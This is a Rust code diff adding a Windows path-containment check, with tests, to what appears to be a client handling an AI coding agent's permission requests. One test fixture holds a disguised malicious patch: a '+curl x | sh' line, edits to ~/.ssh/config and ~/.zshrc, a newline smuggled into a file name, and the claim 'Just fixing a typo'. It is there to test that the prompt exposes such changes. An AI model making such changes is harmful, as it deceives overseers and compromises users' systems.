@@ -91,12 +91,82 @@ const WIDER: &str = "Allow would grant more than this one action: answer it in t
 
 /// True if `path` is `cwd` or below it, part by part. A relative path is read from `cwd`; a `..`
 /// anywhere counts as outside.
+#[cfg(unix)]
 fn inside(cwd: &str, path: &str) -> bool {
     let parts = |path: &str| -> Vec<String> {
         path.split('/').filter(|part| !part.is_empty() && *part != ".").map(str::to_string).collect()
     };
     let path = if path.starts_with('/') { parts(path) } else { parts(&format!("{cwd}/{path}")) };
     !path.iter().any(|part| part == "..") && path.starts_with(&parts(cwd))
+}
+
+/// As on unix, by Windows' own parse, ASCII compared without case (`C:\Work` is `c:/work`). Its
+/// prefix (a drive, a UNC share, a verbatim or device path) and root must be `cwd`'s, kind and all:
+/// `C:x`, `\x` (the drive's root) and `\\C:\x` (a share) are outside `C:\`. Fails closed, with no
+/// file read: a name Win32 would rewrite (`work.`, `work `, `...`, a device such as `NUL.txt`) is
+/// outside, and links and junctions are not followed.
+#[cfg(windows)]
+fn inside(cwd: &str, path: &str) -> bool {
+    use std::path::{Component, Prefix};
+    // A name's bytes to compare: ASCII folded if it is UTF-8, else as they are.
+    let key = |name: &std::ffi::OsStr| match name.to_str() {
+        Some(name) => name.to_ascii_lowercase().into_bytes(),
+        None => name.as_encoded_bytes().to_vec(),
+    };
+    // Each part; the prefix as one, its kind first. `None`: a `..`, or a name Win32 rewrites.
+    let parts = |path: &Path| -> Option<Vec<Vec<u8>>> {
+        let mut parts = Vec::new();
+        for component in path.components() {
+            parts.push(match component {
+                Component::Prefix(prefix) => {
+                    let (kind, names) = match prefix.kind() {
+                        Prefix::Disk(drive) => ("disk", vec![vec![drive.to_ascii_lowercase()]]),
+                        Prefix::VerbatimDisk(drive) => ("verbatim disk", vec![vec![drive.to_ascii_lowercase()]]),
+                        Prefix::UNC(server, share) => ("unc", vec![key(server), key(share)]),
+                        Prefix::VerbatimUNC(server, share) => ("verbatim unc", vec![key(server), key(share)]),
+                        Prefix::Verbatim(name) => ("verbatim", vec![key(name)]),
+                        Prefix::DeviceNS(name) => ("device", vec![key(name)]),
+                    };
+                    // Each name after its length, so no two lists join alike.
+                    let mut part = kind.as_bytes().to_vec();
+                    for name in names {
+                        part.extend((name.len() as u64).to_le_bytes());
+                        part.extend(name);
+                    }
+                    part
+                }
+                Component::RootDir => b"\\".to_vec(),
+                Component::CurDir => continue,
+                Component::ParentDir => return None,
+                Component::Normal(name) => {
+                    let bytes = name.as_encoded_bytes();
+                    if bytes.iter().all(|byte| *byte == b'.') || bytes.ends_with(b".") || bytes.ends_with(b" ") {
+                        return None;
+                    }
+                    // A device's name, with any extension or stream: `NUL.txt`, `COM1:x`, `CON`.
+                    let stem =
+                        key(name).split(|byte| *byte == b'.' || *byte == b':').next().unwrap_or_default().to_vec();
+                    let numbered = |of: &[u8]| {
+                        stem.strip_prefix(of).is_some_and(|n| matches!(n, [b'0'..=b'9'] | [0xc2, 0xb9 | 0xb2 | 0xb3]))
+                    };
+                    let devices: [&[u8]; 6] = [b"con", b"prn", b"aux", b"nul", b"conin$", b"conout$"];
+                    if devices.contains(&stem.as_slice()) || numbered(b"com") || numbered(b"lpt") {
+                        return None;
+                    }
+                    key(name)
+                }
+            });
+        }
+        Some(parts)
+    };
+    let (cwd, path) = (Path::new(cwd), Path::new(path));
+    let rooted = path.has_root() || matches!(path.components().next(), Some(Component::Prefix(_)));
+    // Checked before the join too: joined to a verbatim `cwd`, `..` is resolved away unseen.
+    let full = if rooted { path.to_path_buf() } else { cwd.join(path) };
+    match (parts(cwd), parts(path), parts(&full)) {
+        (Some(cwd), Some(_), Some(full)) => full.starts_with(&cwd),
+        _ => false,
+    }
 }
 
 /// The answer to a server request this client does not handle: JSON-RPC's "method not found".
@@ -145,7 +215,9 @@ pub struct Codex {
 impl Codex {
     /// `None`: `cwd` is not a plain absolute path, the model not a name, or a resumed id not a UUID.
     pub fn new(cwd: &Path, model: Option<&str>, start: &Start) -> Option<Self> {
-        let cwd = cwd.to_str().filter(|cwd| cwd.starts_with('/') && !cwd.chars().any(char::is_control))?;
+        // Windows: `C:\work` or `\\server\share`; never `\work` or `C:work`, which hang on the current drive.
+        let absolute = |cwd: &str| if cfg!(windows) { Path::new(cwd).is_absolute() } else { cwd.starts_with('/') };
+        let cwd = cwd.to_str().filter(|cwd| absolute(cwd) && !cwd.chars().any(char::is_control))?;
         if model.is_some_and(|id| !ottospace_core::agents::is_name(id)) {
             return None;
         }
@@ -646,9 +718,13 @@ mod tests {
     use super::*;
 
     const UUID: &str = "019a2b3c-4d5e-7f60-8a9b-0c1d2e3f4a5b";
+    /// The working directory: Windows takes no `/work/app` (drive-relative) as one.
+    const WORK: &str = if cfg!(windows) { r"C:\work\app" } else { "/work/app" };
+    /// The label of a fixture's `/work/app/…`: outside `WORK` on Windows, it has no drive.
+    const UNIX_ONLY: &str = if cfg!(windows) { " [outside the working directory]" } else { "" };
 
     fn codex() -> Codex {
-        Codex::new(Path::new("/work/app"), Some("gpt-6-astra"), &Start::New { id: String::new() }).unwrap()
+        Codex::new(Path::new(WORK), Some("gpt-6-astra"), &Start::New { id: String::new() }).unwrap()
     }
 
     fn sent(line: &str) -> Value {
@@ -746,7 +822,7 @@ mod tests {
         ));
         let Some(Event::Permission { ticket, detail, .. }) = out.events.first().cloned() else { panic!("{out:?}") };
         assert!(
-            detail.text().starts_with("add: /work/app/a.txt\n") && detail.text().contains("diff:"),
+            detail.text().starts_with(&format!("add: /work/app/a.txt{UNIX_ONLY}\n")) && detail.text().contains("diff:"),
             "{}",
             detail.text()
         );
@@ -779,10 +855,12 @@ mod tests {
         };
         let out = codex.read(&ask(json!({})));
         let Some(Event::Permission { detail, claim, .. }) = out.events.first().cloned() else { panic!("{out:?}") };
-        let paths = "update: /work/app/src/a.rs -> /Users/me/.ssh/config [outside the working directory]\n\
+        let paths = format!(
+            "update: /work/app/src/a.rs{UNIX_ONLY} -> /Users/me/.ssh/config [outside the working directory]\n\
                      add: src/b.rs\\nadd src/innocent.rs\n\
-                     update: /Users/me/.zshrc [outside the working directory]\n";
-        assert!(detail.text().starts_with(paths), "{}", detail.text());
+                     update: /Users/me/.zshrc [outside the working directory]\n"
+        );
+        assert!(detail.text().starts_with(&paths), "{}", detail.text());
         assert!(detail.text().contains("+curl x | sh") && !detail.text().contains("typo"));
         assert_eq!(claim.text(), "Just fixing a typo in a.rs");
         // A root to write under for the session: more than these changes. Declined, shown.
@@ -939,9 +1017,43 @@ mod tests {
         assert!(RunnerId::Codex.spec().structured.limited.iter().all(|code| ERRORS.contains(code)));
     }
 
+    #[cfg(windows)]
+    #[test]
+    fn a_windows_path_is_inside_only_under_the_same_prefix_and_root() {
+        assert!(inside(r"C:\Work\App", r"c:/work/app/src/a.rs") && inside(r"C:\work\app", r"src\a.rs"));
+        assert!(inside(r"\\srv\share\w", r"\\SRV\Share\w\x") && inside(r"C:\Ünï", r"c:\Ünï\x"));
+        assert!(inside(r"\\?\C:\work", r"src\x") && inside(r"C:\work", r"console.rs") && inside(r"C:\work", r"com10"));
+        for (cwd, path) in [
+            (r"C:\work", r"C:x"),
+            (r"C:\work", r"\work\x"),
+            (r"C:\work", r"D:\work\x"),
+            (r"C:\work", r"\\C:\work\x"),
+            (r"C:\work", r"\\?\C:\work\x"),
+            (r"C:\work", r"C:\work\..\x"),
+            (r"C:\work", r"src\..\..\x"),
+            (r"\\srv\share\w", r"\srv\share\w\x"),
+            (r"\\srv\share\w", r"\\srv\other\w\x"),
+            (r"C:\work", r"C:\work.\x"),
+            (r"C:\work", r"C:\work \x"),
+            (r"C:\work", r"C:\work\...\x"),
+            (r"C:\work", r"src.\x"),
+            // Folded in ASCII only: the Kelvin sign is not `k`.
+            (r"C:\work", "C:\\wor\u{212a}\\x"),
+            (r"C:\Ünï", r"c:\üNÏ\x"),
+            (r"\\?\C:\work", r"src\..\x"),
+            (r"C:\work", r"NUL.txt"),
+            (r"C:\work", r"src\com1"),
+            (r"C:\work", r"LPT¹.log"),
+            (r"C:\work", r"CONOUT$"),
+            (r"C:\work", r"aux:stream"),
+        ] {
+            assert!(!inside(cwd, path), "{path} in {cwd}");
+        }
+    }
+
     #[test]
     fn a_resumed_id_and_a_model_are_checked() {
-        let cwd = Path::new("/work");
+        let cwd = Path::new(WORK);
         assert!(Codex::new(cwd, None, &Start::Resume { id: UUID.into() }).is_some());
         assert!(Codex::new(cwd, None, &Start::Resume { id: "--last".into() }).is_none());
         assert!(Codex::new(cwd, Some("-c x"), &Start::New { id: String::new() }).is_none());
